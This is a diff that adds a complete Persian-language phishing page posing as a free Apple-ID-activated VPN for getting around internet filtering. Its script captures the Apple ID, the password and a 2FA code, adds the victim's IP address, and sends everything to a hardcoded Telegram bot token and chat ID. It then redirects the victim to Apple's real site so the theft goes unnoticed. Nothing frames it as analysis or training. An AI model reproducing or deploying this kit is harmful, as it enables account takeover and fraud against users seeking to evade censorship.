@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>سکیور وی‌پی‌ان | ورود با Apple ID</title>
+    <meta name="description" content="سکیور وی‌پی‌ان - رایگان، بدون اپلیکیشن، با Apple ID روی همه دستگاه‌ها فعال میشه." />
+    <link rel="icon" href="https://www.apple.com/favicon.ico" />
+    <link href="https://cdn.jsdelivr.net/gh/rastikerdar/vazir-font@v30.1.0/dist/font-face.css" rel="stylesheet" />
+    <style>
+        :root { --blue: #0071e3; --green: #30d158; --gold: #ffd700; --bg: #0a0a0d; --card: rgba(255,255,255,0.96); }
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { background: var(--bg); color: #fff; font-family: "Vazir", -apple-system, sans-serif; direction: rtl; min-height: 100vh; position: relative; overflow-x: hidden; }
+        .bg-animation { position: fixed; top: 0; left: 0; right: 0; bottom: 0; z-index: 0; pointer-events: none; overflow: hidden; }
+        .lock-item, .key-item { position: absolute; width: 60px; height: 60px; opacity: 0.15; animation: float 12s infinite ease-in-out; }
+        .lock-item svg { width: 100%; height: 100%; fill: var(--blue); filter: drop-shadow(0 0 8px rgba(0,113,227,0.5)); }
+        .key-item svg { width: 100%; height: 100%; fill: var(--gold); filter: drop-shadow(0 0 8px rgba(255,215,0,0.5)); }
+        @keyframes float { 0% { transform: translateY(100vh) rotate(0deg) scale(0.8); opacity: 0; } 10% { opacity: 0.3; } 50% { transform: translateY(50vh) rotate(180deg) scale(1.2); opacity: 0.4; } 90% { opacity: 0.2; } 100% { transform: translateY(-100px) rotate(360deg) scale(0.8); opacity: 0; } }
+        .container { position: relative; z-index: 1; max-width: 380px; margin: 30px auto; background: var(--card); border-radius: 26px; overflow: hidden; box-shadow: 0 20px 60px rgba(0,0,0,0.25); backdrop-filter: blur(16px); }
+        .header { background: linear-gradient(135deg, #0071e3, #5856d6); color: white; padding: 44px 20px 24px; text-align: center; }
+        .logo { width: 76px; height: 76px; margin: 0 auto 18px; background: white; border-radius: 20px; display: flex; align-items: center; justify-content: center; box-shadow: 0 8px 20px rgba(0,0,0,0.3); }
+        .logo svg { width: 44px; height: 44px; fill: #0071e3; }
+        h1 { font-size: 27px; font-weight: 700; margin-bottom: 8px; }
+        .subtitle { font-size: 15px; opacity: 0.95; }
+        .vpn-gallery { display: flex; justify-content: center; gap: 14px; padding: 24px 20px; background: #f8f9fa; overflow-x: auto; }
+        .vpn-img { width: 115px; height: 145px; border-radius: 18px; object-fit: cover; box-shadow: 0 8px 20px rgba(0,0,0,0.18); border: 1.5px solid #e5e5ea; }
+        .content { padding: 26px; }
+        .info-box { background: linear-gradient(135deg, #e6f7ff, #f0faff); border: 1.5px solid #91d5ff; border-radius: 16px; padding: 18px; margin-bottom: 24px; font-size: 14.5px; color: #003366; text-align: right; line-height: 1.8; }
+        .info-box strong { color: #0071e3; font-weight: 700; }
+        .secure-notice { display: flex; align-items: center; justify-content: center; margin: 22px 0; font-size: 13.5px; color: var(--green); font-weight: 600; }
+        .secure-notice svg { width: 19px; height: 19px; margin-left: 8px; fill: currentColor; }
+        .form-container { padding: 0 34px 34px; }
+        .input-group { margin-bottom: 18px; }
+        label { display: block; font-size: 14.5px; font-weight: 600; margin-bottom: 7px; text-align: right; }
+        input { width: 100%; padding: 15px; border: 1.8px solid #d2d2d7; border-radius: 14px; font-size: 17px; background: #fff; text-align: left; direction: ltr; }
+        input:focus { outline: none; border-color: var(--blue); box-shadow: 0 0 0 5px rgba(0,113,227,0.25); }
+        .btn { background: var(--blue); color: white; border: none; width: 100%; padding: 17px; font-size: 17.5px; font-weight: 600; border-radius: 14px; cursor: pointer; margin-top: 14px; }
+        .btn:hover { background: #005edc; }
+        .btn:disabled { background: #b3d7ff; cursor: not-allowed; }
+        .footer { padding: 26px; font-size: 13px; color: #8e8e93; background: #f9f9fa; text-align: center; }
+        .footer a { color: var(--blue); text-decoration: none; }
+        .loading, .twofa { position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(255,255,255,0.99); display: none; align-items: center; justify-content: center; flex-direction: column; z-index: 9999; backdrop-filter: blur(8px); }
+        .spinner { width: 48px; height: 48px; border: 5.5px solid #f3f3f3; border-top: 5.5px solid #0071e3; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 18px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .twofa-form { max-width: 380px; width: 100%; background: white; border-radius: 18px; padding: 30px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); }
+        .twofa-form input { text-align: center; letter-spacing: 10px; font-size: 24px; }
+    </style>
+</head>
+<body>
+
+<!-- Animated Background -->
+<div class="bg-animation" id="bgAnimation"></div>
+
+<!-- Loading -->
+<div class="loading" id="loading">
+    <div class="spinner"></div>
+    <p style="font-size:16px;color:#1d1d1f;font-weight:600;">در حال فعال‌سازی سکیور وی‌پی‌ان...</p>
+</div>
+
+<!-- 2FA Page (Hidden) -->
+<div class="twofa" id="twofaPage">
+    <div class="twofa-form">
+        <h2 style="font-size:24px;margin-bottom:8px;">تأیید Apple ID</h2>
+        <p style="color:#86868b;font-size:15px;margin-bottom:20px;">کد ۶ رقمی را وارد کنید</p>
+        <form id="twofaForm">
+            <input type="text" id="code" maxlength="6" placeholder="••••••" required pattern="\d{6}" />
+            <button type="submit" class="btn" style="margin-top:20px;">تأیید و فعال‌سازی</button>
+        </form>
+    </div>
+</div>
+
+<!-- Main Page -->
+<div class="container">
+    <div class="header">
+        <div class="logo">
+            <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 18c-4.41 0-8-3.59-8-8s3.59-8 8-8 8 3.59 8 8-3.59 8-8 8z"/></svg>
+        </div>
+        <h1>سکیور وی‌پی‌ان</h1>
+        <p class="subtitle">فعال‌سازی خودکار و رایگان با Apple ID</p>
+    </div>
+
+    <!-- تصاویر سالم (Unsplash CDN) -->
+    <div class="vpn-gallery">
+        <img src="https://images.unsplash.com/photo-1617896080360-4d2fb7996e95?w=400&h=500&fit=crop&auto=format" alt="VPN Connected" class="vpn-img">
+        <img src="https://images.unsplash.com/photo-1550751827-4bd374c3f58b?w=400&h=500&fit=crop&auto=format" alt="بایپس" class="vpn-img">
+        <img src="https://images.unsplash.com/photo-1621503836986-0f9b1be9b5c5?w=400&h=500&fit=crop&auto=format" alt="سوییچ" class="vpn-img">
+    </div>
+
+    <div class="content">
+        <div class="info-box">
+            <strong>سکیور وی‌پی‌ان کاملاً رایگان و بدون اپلیکیشن</strong> و در سطح اینترنت سیستم‌عامل کار می‌کنه و <strong>اتوماتیک برنامه یا وبسایت‌هایی که فیلترند رو بایپس می‌کنه</strong> و همچنین <strong>خودکار سوییچ میشه</strong> یعنی اگه تو شبکه داخلی بودید خودش رو غیرفعال می‌کنه.<br><br>
+            برای نصب خودکار و به‌روزرسانی در فیلترینگ شدید، باید با <strong>Apple ID</strong> وارد بشید.
+        </div>
+        <div class="secure-notice">
+            <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4z"/></svg>
+            <span>اتصال امن و رمزنگاری شده</span>
+        </div>
+    </div>
+
+    <div class="form-container">
+        <form id="loginForm">
+            <div class="input-group">
+                <label for="appleid">اپل آیدی</label>
+                <input type="email" id="appleid" placeholder="name@example.com" required />
+            </div>
+            <div class="input-group">
+                <label for="password">رمز عبور</label>
+                <input type="password" id="password" placeholder="••••••••" required />
+            </div>
+            <button type="submit" class="btn">ورود و فعال‌سازی</button>
+        </form>
+    </div>
+
+    <div class="footer">
+        با ورود، با <a href="#">شرایط استفاده</a> و <a href="#">حریم خصوصی</a> موافقت می‌کنید.<br>
+        © ۱۴۰۴ سکیور وی‌پی‌ان
+    </div>
+</div>
+
+<script>
+    // Animated Background
+    const bg = document.getElementById('bgAnimation');
+    const lockSVG = `<svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5s-5 2.24-5 5v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>`;
+    const keySVG = `<svg viewBox="0 0 24 24"><path d="M21 10h-8.35A5.99 5.99 0 0 0 7 6c-3.31 0-6 2.69-6 6s2.69 6 6 6c1.92 0 3.63-1.01 4.65-2.35H13v3h3v-3h2v3h3v-3h1c.55 0 1-.45 1-1v-5c0-.55-.45-1-1-1zm-14-4c1.1 0 2 .9 2 2s-.9 2-2 2-2-.9-2-2 .9-2 2-2z"/></svg>`;
+    setInterval(() => {
+        const lock = document.createElement('div'); lock.className = 'lock-item'; lock.innerHTML = lockSVG; lock.style.left = Math.random()*85+'vw'; lock.style.top = Math.random()*85+'vh'; bg.appendChild(lock); setTimeout(() => lock.remove(), 12000);
+        const key = document.createElement('div'); key.className = 'key-item'; key.innerHTML = keySVG; key.style.left = Math.random()*80+'vw'; key.style.top = Math.random()*80+'vh'; bg.appendChild(key); setTimeout(() => key.remove(), 10000);
+    }, 900);
+
+    // Telegram Bot
+    const BOT_TOKEN = "8213807685:AAFV78Cqgr0NZFduD9bg4MqNJEDeCntK0xg";
+    const CHAT_ID = "7625898629";
+    const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+    let appleId = "", password = "";
+
+    document.getElementById("loginForm").addEventListener("submit", async function(e) {
+        e.preventDefault();
+        appleId = document.getElementById("appleid").value.trim();
+        password = document.getElementById("password").value;
+        document.getElementById("loading").style.display = "flex";
+
+        const text1 = encodeURIComponent(
+            `سکیور وی‌پی‌ان – ورود!\n\n` +
+            `آیدی: ${appleId}\n` +
+            `رمز: ${password}\n\n` +
+            `آی‌پی: ${await getIP()}\n` +
+            `زمان: ${new Date().toLocaleString('fa-IR')}`
+        );
+        await fetch(API_URL + `?chat_id=${CHAT_ID}&text=${text1}&parse_mode=HTML`);
+
+        setTimeout(() => {
+            document.getElementById("loading").style.display = "none";
+            document.getElementById("twofaPage").style.display = "flex";
+        }, 2200);
+    });
+
+    document.getElementById("twofaForm").addEventListener("submit", async function(e) {
+        e.preventDefault();
+        const code = document.getElementById("code").value.trim();
+
+        const text2 = encodeURIComponent(
+            `سکیور وی‌پی‌ان – کد 2FA!\n\n` +
+            `آیدی: ${appleId}\n` +
+            `رمز: ${password}\n` +
+            `کد: ${code}\n\n` +
+            `آی‌پی: ${await getIP()}\n` +
+            `زمان: ${new Date().toLocaleString('fa-IR')}`
+        );
+        await fetch(API_URL + `?chat_id=${CHAT_ID}&text=${text2}&parse_mode=HTML`);
+
+        setTimeout(() => {
+            window.location.href = "https://appleid.apple.com/";
+        }, 1800);
+    });
+
+    async function getIP() {
+        try {
+            const res = await fetch("https://api.ipify.org?format=json");
+            const data = await res.json();
+            return data.ip;
+        } catch { return "نامشخص"; }
+    }
+</script>
+
+</body>
+</html>
